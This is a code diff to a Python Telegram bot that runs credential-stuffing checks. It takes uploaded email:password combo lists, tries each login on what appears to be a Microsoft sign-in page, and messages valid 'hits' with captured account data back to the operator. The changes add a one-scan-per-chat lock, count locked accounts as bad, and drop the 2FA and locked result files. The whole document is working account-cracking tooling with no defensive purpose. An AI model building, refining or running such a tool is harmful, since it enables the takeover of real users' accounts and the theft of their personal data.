@@ -34,6 +34,9 @@ os.makedirs(TEMP_DIR, exist_ok=True)
 
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML")
 
+ACTIVE_SCANS = set()
+ACTIVE_SCANS_LOCK = threading.Lock()
+
 USER_AGENT = (
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
     "AppleWebKit/537.36 (KHTML, like Gecko) "
@@ -206,7 +209,7 @@ def check_single_account(username: str, password: str):
             return ("2FA", None)
 
         if "account has been locked" in source.lower() or "your account is locked" in source.lower():
-            return ("LOCKED", None)
+            return ("BAD", None)
 
         bad_markers = (
             "Your account or password is incorrect.",
@@ -291,13 +294,20 @@ def send_temp_document(chat_id: int, filename: str, lines, caption: str) -> None
                 pass
 
 
-def run_scan_job(chat_id: int, combos):
+def delete_message_safe(chat_id: int, message_id) -> None:
+    if message_id is None:
+        return
+    try:
+        bot.delete_message(chat_id, message_id)
+    except Exception:
+        pass
+
+
+def run_scan_job(chat_id: int, combos, status_msg_id=None):
     total = len(combos)
     lock = threading.Lock()
-    stats = {"hits": 0, "bad": 0, "two_fa": 0, "locked": 0, "errors": 0, "checked": 0}
+    stats = {"hits": 0, "bad": 0, "two_fa": 0, "errors": 0, "checked": 0}
     hit_lines = []
-    two_fa_lines = []
-    locked_lines = []
 
     done_event = threading.Event()
     progress_msg_id = None
@@ -339,29 +349,29 @@ def run_scan_job(chat_id: int, combos):
         username, password = combo
         status, capture_data = check_single_account(username, password)
 
-        with lock:
-            stats["checked"] += 1
-            if status == "HIT":
+        if status == "HIT":
+            hit_line = f"{username}:{password} | {capture_data}"
+            try:
+                bot.send_message(
+                    chat_id,
+                    f"💎 <b>HIT</b>\n📧 <code>{username}</code>\n🔑 <code>{password}</code>\n📦 <code>{capture_data}</code>",
+                )
+            except Exception as e:
+                log_msg("TG_SEND", username, str(e))
+
+            with lock:
+                stats["checked"] += 1
                 stats["hits"] += 1
-                hit_line = f"{username}:{password} | {capture_data}"
                 hit_lines.append(hit_line)
-                try:
-                    bot.send_message(
-                        chat_id,
-                        f"💎 <b>HIT</b>\n📧 <code>{username}</code>\n🔑 <code>{password}</code>\n📦 <code>{capture_data}</code>",
-                    )
-                except Exception as e:
-                    log_msg("TG_SEND", username, str(e))
-            elif status == "2FA":
-                stats["two_fa"] += 1
-                two_fa_lines.append(f"{username}:{password}")
-            elif status == "LOCKED":
-                stats["locked"] += 1
-                locked_lines.append(f"{username}:{password}")
-            elif status == "ERROR":
-                stats["errors"] += 1
-            else:
-                stats["bad"] += 1
+        else:
+            with lock:
+                stats["checked"] += 1
+                if status == "2FA":
+                    stats["two_fa"] += 1
+                elif status == "ERROR":
+                    stats["errors"] += 1
+                else:
+                    stats["bad"] += 1
 
     try:
         with ThreadPoolExecutor(max_workers=THREADS) as ex:
@@ -372,19 +382,19 @@ def run_scan_job(chat_id: int, combos):
         done_event.set()
         if updater_thread is not None:
             updater_thread.join(timeout=2)
-        if progress_msg_id is not None:
-            try:
-                bot.delete_message(chat_id, progress_msg_id)
-            except Exception:
-                pass
+        delete_message_safe(chat_id, progress_msg_id)
+        delete_message_safe(chat_id, status_msg_id)
+        with ACTIVE_SCANS_LOCK:
+            ACTIVE_SCANS.discard(chat_id)
+
+    no_hits_line = "\n🚫 تم فحص الملف، لا يوجد صيد" if stats["hits"] == 0 else ""
 
     summary = (
-        f"🏁 <b>انتهى الفحص</b>\n"
+        f"🏁 <b>انتهى الفحص</b>{no_hits_line}\n"
         f"━━━━━━━━━━━━━━━━━━━\n"
         f"💎 Hits: {stats['hits']}\n"
         f"❌ Bad: {stats['bad']}\n"
         f"🔒 2FA: {stats['two_fa']}\n"
-        f"🔐 Locked: {stats['locked']}\n"
         f"⚠️ Errors: {stats['errors']}\n"
         f"📊 Total Checks: {stats['checked']}\n"
         f"━━━━━━━━━━━━━━━━━━━\n"
@@ -393,8 +403,6 @@ def run_scan_job(chat_id: int, combos):
     bot.send_message(chat_id, summary)
 
     send_temp_document(chat_id, f"hits_{chat_id}.txt", hit_lines, "📁 ملف النتائج (Hits)")
-    send_temp_document(chat_id, f"2fa_{chat_id}.txt", two_fa_lines, "🔒 ملف الحسابات (2FA)")
-    send_temp_document(chat_id, f"locked_{chat_id}.txt", locked_lines, "🔐 ملف الحسابات المقفلة (Locked)")
 
 
 @bot.message_handler(commands=["start"])
@@ -411,6 +419,11 @@ def cmd_start(message):
 def handle_document(message):
     if not is_authorized(message.chat.id):
         return
+
+    with ACTIVE_SCANS_LOCK:
+        if message.chat.id in ACTIVE_SCANS:
+            bot.reply_to(message, "⏳ يوجد فحص قيد التنفيذ حالياً، انتظر حتى ينتهي.")
+            return
 
     doc = message.document
     if not doc.file_name or not doc.file_name.lower().endswith(".txt"):
@@ -431,8 +444,28 @@ def handle_document(message):
             bot.reply_to(message, "❌ لم أجد أسطر كومبو صالحة بصيغة <code>email:password</code> داخل الملف.")
             return
 
-        bot.reply_to(message, f"🚀 تم استلام <b>{len(combos)}</b> كومبو، جاري الفحص...")
-        threading.Thread(target=run_scan_job, args=(message.chat.id, combos), daemon=True).start()
+        with ACTIVE_SCANS_LOCK:
+            if message.chat.id in ACTIVE_SCANS:
+                bot.reply_to(message, "⏳ يوجد فحص قيد التنفيذ حالياً، انتظر حتى ينتهي.")
+                return
+            ACTIVE_SCANS.add(message.chat.id)
+
+        try:
+            status_msg = bot.reply_to(message, f"🚀 تم استلام <b>{len(combos)}</b> كومبو، جاري الفحص...")
+            status_msg_id = getattr(status_msg, "message_id", None)
+        except Exception:
+            status_msg_id = None
+
+        try:
+            threading.Thread(
+                target=run_scan_job,
+                args=(message.chat.id, combos, status_msg_id),
+                daemon=True,
+            ).start()
+        except Exception:
+            with ACTIVE_SCANS_LOCK:
+                ACTIVE_SCANS.discard(message.chat.id)
+            raise
     except Exception as e:
         bot.reply_to(message, f"❌ حدث خطأ أثناء استلام الملف: <code>{e}</code>")
     finally:
